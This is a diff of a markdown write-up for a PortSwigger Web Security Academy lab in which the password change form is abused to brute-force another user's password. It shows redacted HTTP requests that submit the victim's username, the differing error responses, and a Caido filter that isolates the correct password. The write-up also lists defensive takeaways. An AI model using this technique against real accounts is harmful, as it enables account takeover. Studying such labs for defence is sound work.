@@ -2,63 +2,73 @@
 
 <!-- brain:report -->
 - **Platform** PortSwigger Web Security Academy
-- **Source status** Limited detail
+- **Source status** Documented
 
 ## Report overview
 
-The lab's password change function is the only surface in this record. The
-captured request sends the current password, two copies of the new password and
-a username. The record stops after this first request: it does not show a
-password change for the victim, the brute-force loop or a lab outcome.
+The password change form accepted a username alongside the current password
+and two copies of the new password. The application exposed different failure
+responses during the lab. The case ended with a successful sign-in as
+`account-b` and access to the **My account** page.
 
 ## Defensive takeaways
 
-- Bind the password change to the authenticated session and require the current
-  password for that same account.
-- Rate-limit password change attempts and return one generic failure response.
-  A distinct response for a wrong current password or a missing account lets an
-  attacker test candidates.
-- Do not accept an account identifier from the request body when the session
-  already names the account.
+- Identify the account from the authenticated session. A submitted `username`
+  must never select another account for password verification.
+- Require the current password for that account and rate-limit failed checks.
+- Keep rejection messages, status codes and redirects consistent when the
+  underlying difference would disclose another account's credential state.
 
 ## Defensive references
 
 - [Login throttling and trusted client identity](../../../../defensive/techniques/login-throttling.md)
 - [Web authorization and account recovery](../../../../defensive/techniques/web-access-control.md)
-- [Login query security review](../../../../defensive/playbooks/login-query-review.md)
+- [Password change regression checks](../../../../defensive/playbooks/login-query-review.md#review-password-changes)
+- [Caido HTTP history for evidence review](../../../../defensive/tools/caido-http-history.md)
 - [Burp Suite HTTP history for traffic review](../../../../defensive/tools/burp-http-history.md)
 
 <!-- /brain:report -->
 
-> This lab's password change functionality makes it vulnerable to brute-force
-> attacks. To solve the lab, use the list of candidate passwords to brute-force
-> Carlos's account and access his "My account" page.
+**Privacy note.** The lab summary and captures use aliases for accounts and
+hosts. Passwords, session cookies and browser details have been redacted.
+Content lengths reflect the original traffic.
+
+> The lab covers a brute-force vulnerability in the password change form.
+> The objective was to access the **My account** page for `account-b`.
 >
-> Your credentials: `wiener:peter`
+> Initial lab account `account-a` with password `[REDACTED]`
 >
-> Victim's username: `carlos`
+> Second lab account `account-b`
 
 ---
 
-## Capture the password change request
+## Contents
 
-Sign in as `wiener:peter`, open the account page and submit a password change
-with Burp or Caido in interception mode. The request body carries `username`,
-`current-password`, `new-password-1` and `new-password-2`.
+1. [Password change request](#1-capture-the-password-change-request)
+2. [Failure responses](#2-review-the-failure-responses)
+3. [Caido evidence](#3-review-the-caido-record)
+4. [Lab completion](#4-lab-completion)
 
+## 1. Capture the password change request
+
+The first capture comes from the **My account** page after sign-in as
+`account-a`. Inspect the form submission in Burp Suite or Caido. The body
+contains `username`, `current-password`, `new-password-1` and `new-password-2`.
+
+<!-- cmd: http -->
 ```http
 POST /my-account/change-password HTTP/1.1
-Host: 0ab90068035d500d80659ff100c8008a.web-security-academy.net
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Host: lab-a.example.invalid
+User-Agent: [REDACTED]
 Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
-Accept-Language: en-US,en;q=0.9
+Accept-Language: [REDACTED]
 Accept-Encoding: gzip, deflate, br, zstd
 Content-Type: application/x-www-form-urlencoded
 Content-Length: 79
-Origin: https://0ab90068035d500d80659ff100c8008a.web-security-academy.net
+Origin: https://lab-a.example.invalid
 Connection: keep-alive
-Referer: https://0ab90068035d500d80659ff100c8008a.web-security-academy.net/my-account?id=wiener
-Cookie: session=ajaCpehk65Wkj7SN8TBXGNJFBNclFCBj; session=bhuxms3DfcYcERyAJGjBl8ZowBfrtGwB
+Referer: https://lab-a.example.invalid/my-account?id=account-a
+Cookie: session=[REDACTED]; session=[REDACTED]
 Upgrade-Insecure-Requests: 1
 Sec-Fetch-Dest: document
 Sec-Fetch-Mode: navigate
@@ -66,18 +76,106 @@ Sec-Fetch-Site: same-origin
 Sec-Fetch-User: ?1
 Priority: u=0, i
 
-username=wiener&current-password=wiener&new-password-1=1234&new-password-2=1234
+username=account-a&current-password=[REDACTED]&new-password-1=[REDACTED]&new-password-2=[REDACTED]
 ```
 
-### The request is the end of the record
+The browser supplied the account name. The presence of `username` alone
+does not establish which account the server checked.
 
-The capture confirms the endpoint and the fields. The record does not show the
-response, a request for Carlos, a candidate password list or a successful
-sign-in. Treat the brute-force result as unrecorded.
+## 2. Review the failure responses
+
+### An incorrect current password led to a redirect
+
+In a separate failed attempt, the server redirected the browser to the login
+page. The `Location` header identifies the destination.
+
+```http
+HTTP/1.1 302 Found
+Location: /login
+Set-Cookie: session=[REDACTED]; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Encoding: gzip
+Connection: close
+Content-Length: 0
+```
+
+### The form displayed a password warning
+
+This attempt used arbitrary values in all three password fields. The two
+new password fields contained different values.
+
+<!-- cmd: http -->
+```http
+POST /my-account/change-password HTTP/1.1
+Host: lab-b.example.invalid
+User-Agent: [REDACTED]
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: [REDACTED]
+Accept-Encoding: gzip, deflate, br, zstd
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 77
+Origin: https://lab-b.example.invalid
+Connection: keep-alive
+Referer: https://lab-b.example.invalid/my-account/
+Cookie: session=[REDACTED]; session=[REDACTED]
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+
+username=account-a&current-password=[REDACTED]&new-password-1=[REDACTED]&new-password-2=[REDACTED]
+```
+
+**Response excerpt**
+
+```html
+<p class=is-warning>Current password is incorrect</p>
+```
+
+The warning identifies the current password as incorrect. The excerpt
+shows the message displayed on the page but omits the HTTP status code.
+
+## 3. Review the Caido record
+
+### Request recorded in Caido Automate
+
+The request excerpt names `account-b`. It shows the account submitted in the
+form, while the initial account page belonged to `account-a`.
+
+<!-- cmd: http -->
+```http
+POST /my-account/change-password HTTP/1.1
+Host: lab-b.example.invalid
+Referer: https://lab-b.example.invalid/my-account/change-password
+
+username=account-b&current-password=[REDACTED]&new-password-1=[REDACTED]&new-password-2=[REDACTED]
+```
+
+### Recorded results
+
+The following HTTPQL filter appears in the review of the completed Caido run.
+
+```text
+resp.body.ncont:"Current password is incorrect"
+```
+
+The matching entry contained the following form body. A filtered result
+alone cannot confirm that a sign-in succeeded.
+
+```text
+username=account-b&current-password=[REDACTED]&new-password-1=[REDACTED]&new-password-2=[REDACTED]
+```
+
+## 4. Lab completion
+
+Signing in as `account-b` with the recorded password and opening the
+**My account** page completed the lab. This confirmed account access.
+The record contains no evidence of a change to the stored password.
 
 ## Related notes
 
+- [Password reset and change flaws](../../../techniques/creds/password-reset-flaws.md)
 - [Login throttling and lockout failures](../../../techniques/creds/login-throttling-failures.md)
-- [Login throttling and trusted client identity](../../../../defensive/techniques/login-throttling.md)
-- [Web authorization and account recovery](../../../../defensive/techniques/web-access-control.md)
-- [Login query security review](../../../../defensive/playbooks/login-query-review.md)
+- [Authentication cases without a standalone script](../../../scripts/login-username-enumeration/README.md#recorded-cases-without-a-script)
